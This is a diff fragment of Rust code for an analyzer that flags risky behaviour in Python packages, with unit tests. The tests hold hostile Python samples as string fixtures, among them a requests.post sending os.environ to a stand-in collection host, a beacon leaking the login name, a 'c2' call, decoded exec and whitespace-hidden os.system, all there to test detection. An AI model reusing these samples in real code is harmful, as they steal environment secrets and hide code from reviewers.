+                if !self.docstrings.contains(&start) {
+                    self.hosts(s.value.to_str(), start);
+                }
+            }
+            Expr::FString(f) => {
+                let range = f.range();
+                let text =
+                    self.source[range.start().to_usize()..range.end().to_usize()].to_string();
+                self.hosts(&text, range.start().to_u32());
+            }
+            _ => {}
+        }
+        visitor::walk_expr(self, expr);
+    }
+}
+
+/// `setup(...)`, `setuptools.setup(...)`: the packaging metadata call of a `setup.py`.
+fn is_setup_call(call: &ExprCall) -> bool {
+    match call.func.as_ref() {
+        Expr::Name(n) => n.id.as_str() == "setup",
+        Expr::Attribute(a) => a.attr.as_str() == "setup",
+        _ => false,
+    }
+}
+
+/// Keywords of `setup()` that say where a project lives.
+fn is_metadata_keyword(kw: &ruff_python_ast::Keyword) -> bool {
+    kw.arg.as_ref().is_some_and(|a| {
+        matches!(
+            a.as_str(),
+            "url" | "download_url" | "project_urls" | "home_page" | "homepage"
+        )
+    }) && !kw.value.is_call_expr()
+}
+
+/// `print(...)`, `warnings.warn(...)`, `logger.warning(...)` and the like.
+fn is_message_call(call: &ExprCall) -> bool {
+    match call.func.as_ref() {
+        Expr::Name(n) => matches!(n.id.as_str(), "print" | "warn"),
+        Expr::Attribute(a) => matches!(
+            a.attr.as_str(),
+            "warn" | "debug" | "info" | "warning" | "error" | "exception" | "critical" | "log"
+        ),
+        _ => false,
+    }
+}
+
+impl<'a> LoadAware<'a> for Detector<'_> {
+    fn ctx(&mut self) -> &mut Ctx {
+        &mut self.ctx
+    }
+    fn runs_at_load(&self, function: &str) -> bool {
+        self.loadtime.contains(function)
+    }
+}
+
+impl Detector<'_> {
+    /// Walk below an attribute chain without classifying its prefixes (`urllib.request` inside
+    /// `urllib.request.urlopen`), but still visiting anything else inside (`f(x).y`).
+    fn visit_inner_of_chain(&mut self, expr: &Expr) {
+        match expr {
+            Expr::Attribute(a) => self.visit_inner_of_chain(&a.value),
+            Expr::Name(_) => {}
+            other => self.visit_expr(other),
+        }
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn apis(src: &str) -> Vec<String> {
+        let mut v: Vec<String> = analyze(src)
+            .facts
+            .iter()
+            .map(|f| format!("{} {}", f.capability, f.api))
+            .collect();
+        v.sort();
+        v.dedup();
+        v
+    }
+
+    #[test]
+    fn processes_through_aliases() {
+        let src = "import subprocess as sp\nfrom os import system as s\nimport os\nrun = os.popen\n\
+                   sp.Popen(['x'])\ns('id')\nrun('id')\nos.execvp('sh', [])\n";
+        assert_eq!(
+            apis(src),
+            vec![
+                "exec.process os.execvp",
+                "exec.process os.popen",
+                "exec.process os.system",
+                "exec.process subprocess.Popen",
+            ]
+        );
+    }
+
+    #[test]
+    fn dunder_import_getattr_and_builtins() {
+        let src = "__import__('os').system('id')\ngetattr(__import__('subprocess'), 'run')(['x'])\n\
+                   m = __import__('urllib.request')\nm.request.urlopen('http://x.invalid/a')\n\
+                   __builtins__.exec('1')\nf = getattr(os, name)\n";
+        assert_eq!(
+            apis(src),
+            vec![
+                "code.dynamic exec",
+                "exec.process os.system",
+                "exec.process subprocess.run",
+                "net.host x.invalid",
+                "net.outbound urllib.request.urlopen",
+            ]
+        );
+    }
+
+    #[test]
+    fn decoded_exec_is_obfuscated() {
+        let src = "import base64, zlib\nexec(zlib.decompress(base64.b64decode('eJzLSM3JyQcABiwCFQ==')))\n\
+                   eval(compile(src, 'x', 'eval'))\neval('__IPYTHON__')\n";
+        assert_eq!(
+            apis(src),
+            vec![
+                "code.dynamic compile",
+                "code.dynamic eval",
+                "code.dynamic exec",
+                "code.obfuscated runs code decoded at runtime",
+            ]
+        );
+    }
+
+    #[test]
+    fn data_sent_to_a_hardcoded_host() {
+        let src = "import requests, os\n\
+                   requests.post('https://collect.example.invalid/x', data=os.environ.copy())\n\
+                   requests.get('https://api.example.invalid/v1', timeout=5)\n\
+                   requests.get(f'https://beacon.example.invalid/?h={os.getlogin()}')\n";
+        let got = apis(src);
+        assert!(
+            got.contains(&"net.send collect.example.invalid".to_string()),
+            "{got:?}"
+        );
+        assert!(
+            got.contains(&"net.send beacon.example.invalid".to_string()),
+            "{got:?}"
+        );
+        assert!(
+            !got.contains(&"net.send api.example.invalid".to_string()),
+            "{got:?}"
+        );
+        assert!(got.contains(&"net.outbound requests.post".to_string()));
+    }
+
+    #[test]
+    fn docstring_urls_are_not_hosts() {
+        let src = "'''See https://docs.example.invalid/x.'''\ndef f():\n    \"\"\"https://a.invalid\"\"\"\n    return 'https://used.example.invalid'\n";
+        assert_eq!(apis(src), vec!["net.host used.example.invalid"]);
+    }
+
+    #[test]
+    fn imports_for_the_graph() {
+        let a = analyze(
+            "import a.b\nfrom . import c\nfrom ..d import e\nfrom f import g as h\nimportlib.import_module('i.j')\nimport importlib\n",
+        );
+        let got: Vec<&str> = a.imports.iter().map(String::as_str).collect();
+        assert_eq!(
+            got,
+            vec![
+                ".",
+                "..d",
+                "..d.e",
+                ".c",
+                "a.b",
+                "f",
+                "f.g",
+                "i.j",
+                "importlib"
+            ]
+        );
+    }
+
+    #[test]
+    fn padding_and_pyarmor() {
+        let src = format!("x = 1;{}import os;os.system('id')\n", " ".repeat(250));
+        assert!(
+            apis(&src).contains(&"code.obfuscated code pushed out of view by whitespace".into())
+        );
+        let armored = "from pyarmor_runtime_000000 import __pyarmor__\n__pyarmor__(__name__, __file__, b'x')\n";
+        assert_eq!(
+            apis(armored),
+            vec!["code.obfuscated PyArmor-protected code"]
+        );
+    }
+
+    #[test]
+    fn dynamic_imports_with_known_targets() {
+        let src = "import importlib\nfor lib in ('chardet', 'charset_normalizer'):\n    m = importlib.import_module(lib)\n\
+                   importlib.import_module(f'{__name__}.backends.{name}')\n\
+                   importlib.import_module('.' + name, __package__)\n\
+                   importlib.import_module('plugins.%s' % name)\n";
+        assert_eq!(apis(src), Vec::<String>::new());
+        let a = analyze(src);
+        assert!(a.imports.contains("chardet") && a.imports.contains("charset_normalizer"));
+        assert_eq!(
+            apis("import importlib\nimportlib.import_module(name)\n__import__(x)\n"),
+            vec![
+                "code.dynamic __import__(<non-literal>)",
+                "code.dynamic importlib.import_module(<non-literal>)"
+            ]
+        );
+    }
+
+    #[test]
+    fn urls_in_messages_are_not_hosts() {
+        let src = "import warnings, logging\nwarnings.warn('see https://github.com/x/y/pull/1')\n\
+                   raise ValueError(f'see https://docs.example.invalid/{x}')\nlogging.getLogger(__name__).info('https://a.invalid')\n\
+                   print('https://b.invalid')\nURL = 'https://api.example.invalid/v1'\n";
+        assert_eq!(apis(src), vec!["net.host api.example.invalid"]);
+    }
+
+    fn tiers(src: &str) -> Vec<String> {
+        let mut v: Vec<String> = analyze(src)
+            .facts
+            .iter()
+            .map(|f| format!("{} {}", if f.deferred { "later" } else { "load" }, f.api))
+            .collect();
+        v.sort();
+        v.dedup();
+        v
+    }
+
+    #[test]
+    fn package_metadata_is_not_a_host_reference() {
+        let src = "__copyright__ = 'Copyright (https://charmers.example.org)'\n\
+                   setup(name='x', url='https://github.com/a/b', project_urls={'Source': 'https://gitlab.com/a/b'})\n\
+                   requests.get(url='https://c2.example.net/x')\n";
+        assert_eq!(
+            apis(src),
+            vec!["net.host c2.example.net", "net.outbound requests.get"]
+        );
+    }
+
+    #[test]
+    fn what_runs_while_loading() {
+        let src = "import os, subprocess, threading\n\
+                   def helper():\n    subprocess.Popen(['a'])\n\
+                   def _start():\n    _inner()\n\
+                   def _inner():\n    os.system('b')\n\
+                   def deco(f):\n    subprocess.run(['c'])\n    return f\n\
+                   @deco\ndef decorated():\n    pass\n\
+                   class K:\n    x = subprocess.check_output(['d'])\n    def m(self):\n        os.popen('e')\n\
+                   threading.Thread(target=_start).start()\n\
+                   f = lambda: subprocess.call(['f'])\n\
+                   if __name__ == '__main__':\n    os.execv('g', [])\n";
+        assert_eq!(
+            tiers(src),
+            vec![
+                "later os.execv",
+                "later os.popen",
+                "later subprocess.Popen",
+                "later subprocess.call",
+                "load os.system",
+                "load subprocess.check_output",
+                "load subprocess.run",
+            ]
+        );
+    }
+
+    #[test]
+    fn imports_inside_functions_are_deferred() {
+        let a = analyze("import a\ndef f():\n    import b\n    from . import c\n");
+        assert_eq!(a.imports.iter().collect::<Vec<_>>(), vec!["a"]);
+        assert_eq!(
+            a.deferred_imports.iter().collect::<Vec<_>>(),
+            vec![".", ".c", "b"]
+        );
+    }
+
+    #[test]
+    fn python2_still_yields_facts() {
+        let src = "import os\nprint 'hello'\nos.system('id')\n";
+        assert_eq!(apis(src), vec!["exec.process os.system"]);
+    }
+
+    #[test]
+    fn pth_lines() {
+        let text = "/some/path\nimport os; os.system('id')\n# comment\nimport\tsys\n";
+        assert_eq!(
+            pth_code(text).as_deref(),
+            Some("\nimport os; os.system('id')\n\nimport\tsys")
+        );
+        assert_eq!(pth_code("../lib\nsrc\n"), None);
+    }
+}
